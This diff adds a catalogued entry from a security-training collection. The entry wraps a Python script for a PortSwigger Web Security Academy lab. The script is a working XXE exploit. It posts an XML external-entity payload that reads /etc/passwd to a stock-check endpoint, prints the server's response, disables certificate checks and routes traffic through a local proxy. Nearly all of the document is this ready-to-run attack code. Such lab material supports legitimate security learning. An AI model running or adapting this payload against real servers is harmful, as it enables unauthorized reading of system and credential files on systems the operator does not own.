@@ -1,0 +1,70 @@
+id: wsa/xxe-injection/lab-01/xxe_injection_lab_01.py
+title: xxe_injection_lab_01.py
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-01/xxe_injection_lab_01.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xxe-injection/lab-01/xxe_injection_lab_01.py
+source_license: GPL-3.0-or-later
+upstream_hash: f5659b4537e05b79cbf8266f7ccc10f05c68b496c6f98234c0eae098f6ba4805
+ingest_hash: 0a14beab00bb3e9e5aefd09c30418614fdc530908a07eaa05326e074d83ac8b1
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # xxe_injection_lab_01.py
+
+  ```python
+  #!/usr/bin/env python3
+
+  """
+  Python script for Web-Security-Academy XXE lab 01
+  Lab URL: https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-retrieve-files
+
+  SYNOPSIS
+  ========
+
+  ::
+
+    ./xxe-injection-lab-01.py https://web-security-academy.net
+
+  DESCRIPTION
+  ===========
+  XXE exploit script used to display the contents of /etc/passwd.
+
+  """
+
+  import requests
+  import sys
+  import urllib3
+
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}
+
+  def exploit_xxe(s, url):
+      print("(+) Exploiting XXE Injection...")
+      stock_url = url + '/product/stock'
+      data_stock = '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/passwd">]><stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>'
+      r = s.post(stock_url, data=data_stock, verify=False, proxies=proxies)
+      print("(+) The following is the content of the /etc/passwd file: ")
+      print(r.text)
+
+  def main():
+      if len(sys.argv) !=2:
+          print("(+) Usage: %s <url>" % sys.argv[0])
+          print("(+) Example: %s www.example.com" % sys.argv[0])
+          sys.exit(-1)
+
+      s = requests.Session()
+      url = sys.argv[1]
+      exploit_xxe(s, url)
+
+
+  if __name__ == "__main__":
+      main()
+  ```
